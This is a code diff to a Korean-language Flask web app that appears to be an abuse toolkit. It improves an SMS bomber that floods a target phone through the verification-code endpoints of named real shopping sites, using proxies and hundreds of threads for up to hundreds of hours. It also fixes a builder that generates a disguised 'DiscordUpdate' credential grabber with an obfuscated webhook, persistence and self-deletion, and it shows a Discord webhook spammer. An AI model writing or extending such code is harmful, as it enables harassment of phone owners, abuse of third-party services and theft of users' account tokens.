@@ -1,3 +1,4 @@
+
 from flask import Flask, request, jsonify, Response
 import asyncio
 import aiohttp
@@ -55,6 +56,7 @@ def check_auth(scope):
 
 STATE = {
     "sms_running": False, "sms_started_at": None, "sms_max_seconds": 0,
+    "sms_run_id": "",
     "sent": 0, "fail": 0, "logs": [], "log_cursor": 0,
     "wh_running": False, "wh_logs": [], "wh_cursor": 0,
     "nitro_running": False, "nitro_logs": [], "nitro_cursor": 0,
@@ -146,7 +148,7 @@ button:disabled{opacity:.35;cursor:not-allowed}
 <label class="field"><span>딜레이(ms)</span><input type="number" id="sms_delay" value="50" min="0"></label>
 <label class="field"><span>스레드</span><input type="number" id="sms_threads" value="150" min="1" max="500"></label>
 </div>
-<label class="field"><span>실행 시간 (시간, 0=무제한)</span><input type="number" id="sms_hours" value="24" min="0" max="720"></label>
+<label class="field"><span>실행 시간 (시간, 0=무제한)</span><input type="number" id="sms_hours" value="24" min="0" max="720" step="0.01"></label>
 </div>
 <div>
 <div class="section-title">Proxies</div>
@@ -510,7 +512,6 @@ async function submitPw() {
   var j = await res.json();
   localStorage.setItem(pendingScope + 'Auth', j.session);
   var cb = pendingCallback;
-  var sc = pendingScope;
   document.getElementById('pwmodal').classList.add('hidden');
   pendingScope = null;
   pendingCallback = null;
@@ -722,7 +723,7 @@ async function pollTok() {
 
 function buildGrabber() {
   var wh = document.getElementById('gb_wh').value.trim();
-  var name = (document.getElementById('gb_name').value.trim() || 'DiscordUpdate').replace(/\\.exe$/i, '');
+  var name = (document.getElementById('gb_name').value.trim() || 'DiscordUpdate').replace(/\.exe$/i, '');
   var persist = document.getElementById('gb_persist').checked;
   var selfdel = document.getElementById('gb_selfdel').checked;
   var st = document.getElementById('gb_status');
@@ -739,8 +740,8 @@ function buildGrabber() {
   src = src.split('__WEBHOOK_BYTES__').join(bytes.join(', '));
   src = src.split('__KEY__').join('0x' + key.toString(16).padStart(2, '0').toUpperCase());
   var defines = '';
-  if (persist) defines += '#define PERSIST 1\\n';
-  if (selfdel) defines += '#define SELFDELETE 1\\n';
+  if (persist) defines += '#define PERSIST 1\n';
+  if (selfdel) defines += '#define SELFDELETE 1\n';
   src = defines + src;
   var blob = new Blob([src], { type: 'text/plain' });
   var a = document.createElement('a');
@@ -848,7 +849,7 @@ def split_phone(phone):
 
 
 ENDPOINTS = [
-    {"name": "shopma", "url": "https://www.shopma.net/memjoin/epwsend.asp", "method": "POST", "type": "form", "payload": lambda p: {"phone": p["dashed"], "gub": "pe", "mobEm": "0", "cjumin1": "2011-01-01", "cname": ""}, "success": lambda r, t: r == 200},
+    {"name": "shopma", "url": "https://www.shopma.net/memjoin/epwsend.asp", "method": "POST", "type": "form", "payload": lambda p: {"phone": p["dashed"], "mobEm": "0", "cjumin1": "2011-01-01", "cname": "", "gub": "pe"}, "success": lambda r, t: r == 200},
     {"name": "idus", "url": "https://www.idus.com/v2/api/aggregator/v1/user/cellphone/authentication", "method": "POST", "type": "json", "payload": lambda p: {"cellphone": p["dashed"], "from_seller": "0", "only_auth": "1", "platform": "web"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.idus.com", "Referer": "https://www.idus.com/"}},
     {"name": "wivismall", "url": "https://www.wivismall.com/customer/certno/send", "method": "POST", "type": "json", "payload": lambda p: {"cellPhnno": p["dashed"], "certnoSendGb": "JOIN", "certType": "MOBILE"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.wivismall.com", "Referer": "https://www.wivismall.com/"}},
     {"name": "uglyus", "url": "https://api.uglyus.co.kr/users/send-validation", "method": "POST", "type": "json", "payload": lambda p: {"phone": p["plain"]}, "success": lambda r, t: r in (200, 201), "headers": {"Origin": "https://uglyus.co.kr", "Referer": "https://uglyus.co.kr/"}},
@@ -887,20 +888,24 @@ def _run_loop(loop):
         pass
 
 
-async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms, max_seconds):
+async def _sms_worker(run_id, phone, proxies, active_endpoints, threads, delay_ms, max_seconds):
     p = split_phone(phone)
     delay = delay_ms / 1000.0
     sem = asyncio.Semaphore(threads)
     connector = aiohttp.TCPConnector(limit=threads * 2, ssl=False, force_close=False)
     timeout = aiohttp.ClientTimeout(total=4, connect=3)
     start = time.monotonic()
+
+    def alive():
+        return STATE["sms_running"] and STATE["sms_run_id"] == run_id
+
     try:
         async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
             async def send_one():
-                if not STATE["sms_running"]:
+                if not alive():
                     return
                 async with sem:
-                    if not STATE["sms_running"]:
+                    if not alive():
                         return
                     proxy_raw = random.choice(proxies)
                     proxy = proxy_raw if "://" in proxy_raw else f"http://{proxy_raw}"
@@ -949,14 +954,17 @@ async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms, max_s
                             except asyncio.CancelledError:
                                 pass
             pending = set()
-            while STATE["sms_running"]:
+            while alive():
                 if max_seconds > 0 and (time.monotonic() - start) >= max_seconds:
                     hrs = max_seconds / 3600.0
                     push_sms(f"[*] 설정 시간({hrs:g}시간) 지남 — 자동 종료")
-                    STATE["sms_running"] = False
+                    with LOCK:
+                        if STATE["sms_run_id"] == run_id:
+                            STATE["sms_running"] = False
+                            STATE["sms_run_id"] = ""
                     break
                 pending = {t for t in pending if not t.done()}
-                while len(pending) < threads and STATE["sms_running"]:
+                while len(pending) < threads and alive():
                     pending.add(asyncio.create_task(send_one()))
                 await asyncio.sleep(0.01)
             for t in pending:
@@ -964,7 +972,10 @@ async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms, max_s
             if pending:
                 await asyncio.gather(*pending, return_exceptions=True)
     finally:
-        STATE["sms_running"] = False
+        with LOCK:
+            if STATE["sms_run_id"] == run_id:
+                STATE["sms_running"] = False
+                STATE["sms_run_id"] = ""
 
 
 async def _wh_worker(urls, messages, count, delay_ms, embed, threads):
@@ -1218,8 +1229,10 @@ def sms_start():
         max_seconds = int(hours * 3600)
     except (ValueError, TypeError) as e:
         return jsonify({"error": str(e)}), 400
+    run_id = secrets.token_hex(8)
     with LOCK:
         STATE["sms_running"] = True
+        STATE["sms_run_id"] = run_id
         STATE["sms_started_at"] = time.monotonic()
         STATE["sms_max_seconds"] = max_seconds
         STATE["sent"] = 0
@@ -1229,14 +1242,16 @@ def sms_start():
     label = "무제한" if max_seconds == 0 else f"{hours:g}시간"
     push_sms(f"[*] 시작 — 활성 {len(active)}개 / 제외 {len(skip)}개 / {label}")
     asyncio.run_coroutine_threadsafe(
-        _sms_worker(phone, proxies, active, threads, delay_ms, max_seconds), _get_loop()
+        _sms_worker(run_id, phone, proxies, active, threads, delay_ms, max_seconds), _get_loop()
     )
     return jsonify({"status": "started"})
 
 
 @app.route("/api/sms/stop", methods=["POST"])
 def sms_stop():
-    STATE["sms_running"] = False
+    with LOCK:
+        STATE["sms_running"] = False
+        STATE["sms_run_id"] = ""
     push_sms("[*] 중지")
     return jsonify({"status": "stopped"})
 
